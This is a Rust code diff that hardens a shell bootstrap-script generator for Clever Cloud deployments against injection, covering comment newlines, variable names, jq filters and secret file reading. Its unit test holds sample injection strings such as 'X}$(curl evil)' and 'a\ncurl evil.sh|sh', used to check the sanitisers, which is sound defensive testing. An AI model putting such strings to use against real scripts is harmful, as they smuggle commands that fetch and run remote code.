@@ -17,12 +17,40 @@ fn sq(s: &str) -> String {
     format!("'{}'", s.replace('\'', "'\\''"))
 }
 
+/// Texte sûr dans un commentaire shell : un saut de ligne y terminerait le
+/// commentaire et ferait exécuter la suite.
+fn comment(s: &str) -> String {
+    s.chars().map(|c| if c.is_control() { ' ' } else { c }).collect()
+}
+
+/// Nom de variable shell (POSIX) : seul ce qui passe ce filtre est interpolé
+/// dans une expansion `${…}`.
+fn is_shell_name(s: &str) -> bool {
+    let mut c = s.chars();
+    c.next().is_some_and(|f| f.is_ascii_alphabetic() || f == '_') && c.all(|x| x.is_ascii_alphanumeric() || x == '_')
+}
+
+/// Mot sûr dans le message d'une expansion `${X:?message}`, lui-même
+/// soumis à l'expansion : tout ce qui n'est pas alphanumérique, `.`, `_` ou
+/// `-` est remplacé.
+fn safe_word(s: &str) -> String {
+    s.chars().map(|c| if c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-') { c } else { '_' }).collect()
+}
+
+/// Lecture exacte d'un fichier de secret dans une variable : `$(cat …)`
+/// retirerait les sauts de ligne finaux, le `.` sentinelle les garde (même
+/// contenu que le `file()` de Terraform).
+const READ_FILE_FN: &str = "cc_read_file() { local v; v=\"$(cat -- \"$2\" && printf .)\"; printf -v \"$1\" '%s' \"${v%.}\"; }";
+
 pub struct Options<'a> {
     pub out_dir: &'a std::path::Path,
     pub project_dir: &'a std::path::Path,
 }
 
-fn template(t: &Template, plan: &Plan, app: &App, project_rel: &str) -> String {
+/// Un template en mot shell. Les lectures de fichiers de secrets sont
+/// ajoutées à `pre` (lignes à placer avant la commande), les refus à
+/// `diags`.
+fn template(t: &Template, plan: &Plan, app: &App, opts: &Options<'_>, pre: &mut Vec<String>, counter: &mut usize, diags: &mut Diagnostics) -> String {
     let mut out = String::new();
     for seg in &t.0 {
         match seg {
@@ -35,8 +63,19 @@ fn template(t: &Template, plan: &Plan, app: &App, project_rel: &str) -> String {
             // Expansée par le shim au démarrage : littérale.
             Segment::Ref(Reference::AddonEnv { var, .. }) => out.push_str(&sq(&format!("${{{var}}}"))),
             Segment::Ref(Reference::Secret { name }) => match app.secrets.iter().find(|s| &s.name == name).map(|s| &s.source) {
-                Some(SecretSource::File { path }) => out.push_str(&format!("\"$(cat {})\"", sq(&format!("{project_rel}/{}", path.trim_start_matches("./"))))),
-                Some(SecretSource::Environment { var }) => out.push_str(&format!("\"${{{var}:?variable {var} requise pour le secret {name}}}\"")),
+                Some(SecretSource::File { path }) => {
+                    // Chemin hors projet : absolu, `join` le garde tel quel.
+                    let abs = opts.project_dir.join(path.trim_start_matches("./"));
+                    let rel = super::terraform::pathdiff(&abs, opts.out_dir);
+                    *counter += 1;
+                    pre.push(format!("cc_read_file CC_SECRET_{counter} {}", sq(&rel)));
+                    out.push_str(&format!("\"${{CC_SECRET_{counter}}}\""));
+                }
+                Some(SecretSource::Environment { var }) if is_shell_name(var) => out.push_str(&format!("\"${{{var}:?variable {var} requise pour le secret {}}}\"", safe_word(name))),
+                Some(SecretSource::Environment { var }) => {
+                    diags.push(Diagnostic::error("script-secret-variable", format!("`{}` : le secret `{name}` vient de la variable {var:?}, qui n'est pas un nom de variable shell ([A-Za-z_][A-Za-z0-9_]*) ; bootstrap.sh ne peut pas la lire sans risque", app.service)));
+                    out.push_str(&sq(&format!("<secret {name}>")));
+                }
                 None => out.push_str(&sq(&format!("<secret {name}>"))),
             },
         }
@@ -48,16 +87,18 @@ fn template(t: &Template, plan: &Plan, app: &App, project_rel: &str) -> String {
 }
 
 pub fn emit(plan: &Plan, opts: &Options<'_>, diags: &mut Diagnostics) -> String {
-    let project_rel = super::terraform::pathdiff(opts.project_dir, opts.out_dir);
-    let project_rel = if project_rel.is_empty() { ".".to_string() } else { project_rel };
     let mut s = String::new();
     let _ = writeln!(s, "#!/usr/bin/env bash");
-    let _ = writeln!(s, "# Bootstrap généré par clever-compose pour le projet `{}` (spec {}).", plan.project, plan.spec_hash);
+    let _ = writeln!(s, "# Bootstrap généré par clever-compose pour le projet `{}` (spec {}).", comment(&plan.project), comment(&plan.spec_hash));
     let _ = writeln!(s, "# À usage unique : ce script crée les ressources, il ne les réconcilie pas.");
     let _ = writeln!(s, "# Les dépôts synthétiques sont attendus dans ./repos/<service> (export).");
     let _ = writeln!(s, "set -euo pipefail");
     let _ = writeln!(s, "ORG=\"${{CLEVER_COMPOSE_ORG:?organisation Clever Cloud requise (orga_xxx ou user_xxx)}}\"");
     let _ = writeln!(s, "cd \"$(dirname \"$0\")\"");
+    let file_secrets = plan.resources.iter().any(|r| matches!(r, Resource::App(a) if a.secrets.iter().any(|b| matches!(b.source, SecretSource::File { .. }))));
+    if file_secrets {
+        let _ = writeln!(s, "{READ_FILE_FN}");
+    }
     let _ = writeln!(s);
 
     let groups: Vec<&NetworkGroup> = plan.resources.iter().filter_map(|r| if let Resource::NetworkGroup(g) = r { Some(g) } else { None }).collect();
@@ -80,11 +121,12 @@ pub fn emit(plan: &Plan, opts: &Options<'_>, diags: &mut Diagnostics) -> String 
             let version = a.version.as_ref().map(|v| format!(" --addon-version {}", sq(v))).unwrap_or_default();
             let options: String = a.options.iter().map(|(k, v)| format!(" --option {}", sq(&format!("{k}={v}")))).collect();
             if a.external {
-                let _ = writeln!(s, "# addon existant {} : réutilisé, jamais créé ni supprimé ici", sq(&a.name));
+                let _ = writeln!(s, "# addon existant {} : réutilisé, jamais créé ni supprimé ici", comment(&sq(&a.name)));
             } else {
                 let _ = writeln!(s, "clever addon create {} {} --plan {} --region {}{}{} -o \"$ORG\"", sq(&a.provider), sq(&a.name), sq(&a.plan), sq(&a.region), version, options);
             }
-            let _ = writeln!(s, "ADDON_{}=\"$(clever addon list -o \"$ORG\" -F json | jq -r '.[] | select(.name == {}) | .addonId')\"", ident(&a.service), sq(&a.name).replace('\'', "\""));
+            // Le nom passe à jq par `--arg`, jamais dans le filtre.
+            let _ = writeln!(s, "ADDON_{}=\"$(clever addon list -o \"$ORG\" -F json | jq -r --arg n {} '.[] | select(.name == $n) | .addonId')\"", ident(&a.service), sq(&a.name));
             if !a.buckets.is_empty() {
                 // Les clés de l'addon, puis un `mb` idempotent par bucket
                 // (s3cmd, le client S3 le plus courant sur le poste).
@@ -94,7 +136,7 @@ pub fn emit(plan: &Plan, opts: &Options<'_>, diags: &mut Diagnostics) -> String 
                 }
             }
             if a.private {
-                let _ = writeln!(s, "ADDON_REAL_{}=\"$(clever addon list -o \"$ORG\" -F json | jq -r '.[] | select(.name == {}) | .realId')\"", ident(&a.service), sq(&a.name).replace('\'', "\""));
+                let _ = writeln!(s, "ADDON_REAL_{}=\"$(clever addon list -o \"$ORG\" -F json | jq -r --arg n {} '.[] | select(.name == $n) | .realId')\"", ident(&a.service), sq(&a.name));
             }
         }
         let _ = writeln!(s);
@@ -112,8 +154,19 @@ pub fn emit(plan: &Plan, opts: &Options<'_>, diags: &mut Diagnostics) -> String 
         if let Source::Context { .. } = a.source {
             let _ = writeln!(s, "clever env set --app \"$APP_{}\" CC_DOCKERFILE {}", ident(&a.service), sq(crate::plan::sources::CONTEXT_DOCKERFILE));
         }
+        // Registre privé : mêmes `CC_DOCKER_LOGIN_*` que `up`, identifiants
+        // pris dans l'environnement du script (jamais écrits dans le
+        // fichier), comme les variables sensibles de Terraform.
+        if let Source::Synthetic { image, private_registry: true, .. } = &a.source {
+            let host = crate::plan::registry::registry_host(image);
+            let v = ident(&host).to_ascii_uppercase();
+            diags.push(Diagnostic::warning("script-registry", format!("`{}` : image du registre privé {host} ; bootstrap.sh attend REGISTRY_{v}_USER et REGISTRY_{v}_PASSWORD dans l'environnement (posés en CC_DOCKER_LOGIN_*)", a.service)));
+            let _ = writeln!(s, "clever env set --app \"$APP_{}\" CC_DOCKER_LOGIN_SERVER {}", ident(&a.service), sq(&host));
+            let _ = writeln!(s, "clever env set --app \"$APP_{}\" CC_DOCKER_LOGIN_USERNAME \"${{REGISTRY_{v}_USER:?utilisateur du registre privé requis}}\"", ident(&a.service));
+            let _ = writeln!(s, "clever env set --app \"$APP_{}\" CC_DOCKER_LOGIN_PASSWORD \"${{REGISTRY_{v}_PASSWORD:?mot de passe du registre privé requis}}\"", ident(&a.service));
+        }
         for t in &a.tags {
-            let _ = writeln!(s, "# tag : {t}");
+            let _ = writeln!(s, "# tag : {}", comment(t));
         }
     }
     let _ = writeln!(s);
@@ -146,9 +199,15 @@ pub fn emit(plan: &Plan, opts: &Options<'_>, diags: &mut Diagnostics) -> String 
     }
 
     let _ = writeln!(s, "# Variables d'environnement (les FQDN des membres sont connus dès la création)");
+    let mut counter = 0;
     for a in &apps {
         for e in &a.env {
-            let _ = writeln!(s, "clever env set --app \"$APP_{}\" {} {}", ident(&a.service), sq(&e.key), template(&e.value, plan, a, &project_rel));
+            let mut pre = Vec::new();
+            let value = template(&e.value, plan, a, opts, &mut pre, &mut counter, diags);
+            for line in pre {
+                let _ = writeln!(s, "{line}");
+            }
+            let _ = writeln!(s, "clever env set --app \"$APP_{}\" {} {value}", ident(&a.service), sq(&e.key));
         }
     }
     let _ = writeln!(s);
@@ -192,4 +251,17 @@ pub fn emit(plan: &Plan, opts: &Options<'_>, diags: &mut Diagnostics) -> String 
         let _ = writeln!(s, ")");
     }
     s
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn interpolated_names_are_checked() {
+        assert!(is_shell_name("DB_PASS") && is_shell_name("_x1"));
+        assert!(!is_shell_name("MY-VAR") && !is_shell_name("X}$(curl evil)") && !is_shell_name("1A") && !is_shell_name(""));
+        assert_eq!(safe_word("a}$(b)"), "a___b_");
+        assert_eq!(comment("a\ncurl evil.sh|sh"), "a curl evil.sh|sh");
+    }
 }
